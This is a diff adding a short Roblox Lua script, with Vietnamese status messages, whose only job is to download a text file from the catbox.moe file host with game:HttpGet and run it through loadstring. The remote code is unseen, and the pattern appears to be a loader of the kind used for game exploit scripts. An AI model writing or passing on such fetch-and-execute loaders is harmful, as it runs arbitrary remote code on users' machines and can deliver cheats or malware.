@@ -1,0 +1,11 @@
+print("Đang tải script từ Catbox...")
+
+local success, err = pcall(function()
+    loadstring(game:HttpGet("https://files.catbox.moe/qnmfi6.txt"))()
+end)
+
+if success then
+    print("Đã chạy script thành công!")
+else
+    warn("Lỗi khi chạy script: "..err)
+end
